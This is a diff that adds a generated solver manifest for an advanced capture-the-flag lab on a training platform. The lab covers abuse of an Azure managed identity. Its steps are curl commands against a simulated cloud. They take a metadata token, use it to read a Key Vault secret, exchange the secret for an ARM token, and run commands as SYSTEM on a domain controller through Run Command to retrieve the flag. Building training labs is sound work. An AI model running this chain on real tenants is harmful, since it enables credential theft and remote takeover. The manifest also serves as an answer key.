@@ -1,0 +1,53 @@
+# Generated from platform/labs/Identity/identity-2-2-managed-identity-to-runcommand/lab.yaml by scripts/generate-lab-manifests.py.
+# Do not edit by hand; change the lab definition or the generator.
+lab_id: identity-2-2-managed-identity-to-runcommand
+track: Identity
+difficulty: advanced
+source: platform/labs/Identity/identity-2-2-managed-identity-to-runcommand/lab.yaml
+expected_services:
+- port: 80
+  protocol: tcp
+- port: 443
+  protocol: tcp
+- port: 8080
+  protocol: tcp
+health_timeout_seconds: 60
+solver:
+  image: ocr-tester:latest
+  command: /tests/identity-2-2-managed-identity-to-runcommand.sh
+  steps:
+  - name: Cloud control plane health endpoint responds
+    command: curl -s -o /dev/null -w '%{http_code}' http://{target.cloud}:8080/health
+    expect: '200'
+  - name: The metadata endpoint rejects requests without the Metadata header
+    command: curl -s -o /dev/null -w '%{http_code}' "http://{target.cloud}:8080/metadata/identity/oauth2/token?resource=https://vault.azure.net"
+    expect: '400'
+  - name: The web01 managed identity receives a Key Vault token
+    command: 'curl -s -H ''Metadata: true'' "http://{target.cloud}:8080/metadata/identity/oauth2/token?resource=https://vault.azure.net" | grep -o ''imds-kv-token-9f2b4d'''
+    expect: imds-kv-token-9f2b4d
+  - name: The Key Vault token reads the deployment client secret
+    command: 'curl -s -H ''Authorization: Bearer imds-kv-token-9f2b4d'' http://{target.cloud}:8080/keyvault/secrets/mizanpay-deploy-client-secret | grep -o ''deploy-secret-2f9a7c3e'''
+    expect: deploy-secret-2f9a7c3e
+  - name: The deployment client secret is exchanged for an ARM token
+    command: curl -s -X POST -d 'grant_type=client_credentials&client_id=782c556c-af34-415b-be50-660359cdeb8d&client_secret=deploy-secret-2f9a7c3e&scope=https://management.azure.com/.default' http://{target.cloud}:8080/oauth2/token | grep -o 'arm-deploy-token-782c556c'
+    expect: arm-deploy-token-782c556c
+  - name: Azure Run Command executes a script as SYSTEM on dc01
+    command: 'curl -s -X POST -H ''Authorization: Bearer arm-deploy-token-782c556c'' --data-urlencode ''script=whoami'' http://{target.cloud}:8080/arm/vms/dc01/runCommand | grep -o ''SYSTEM'''
+    expect: SYSTEM
+  - name: The Custom Script Extension accepts a rewritten command
+    command: 'curl -s -X POST -H ''Authorization: Bearer arm-deploy-token-782c556c'' --data-urlencode ''commandToExecute=whoami'' http://{target.cloud}:8080/arm/vms/dc01/extensions/mzc-bootstrap | grep -o ''Succeeded'''
+    expect: Succeeded
+  - name: The incident log records Run Command activity
+    command: curl -s http://{target.cloud}:8080/logs/incident | grep -o 'RUNCOMMAND/ACTION' | head -n 1
+    expect: RUNCOMMAND/ACTION
+  - name: Azure Run Command recovers the assessment token from dc01
+    command: 'curl -s -X POST -H ''Authorization: Bearer arm-deploy-token-782c556c'' --data-urlencode ''script=type C:\Windows\Temp\flag.txt'' http://{target.cloud}:8080/arm/vms/dc01/runCommand | grep -o ''OCR{[^}]*}'''
+    expect: '{flag}'
+expected_flag_count: 1
+expected_flag: '{flag}'
+forbidden_networks:
+- control-plane
+- database
+- other-learners
+max_memory_mb: 384
+max_cpu: 0.4
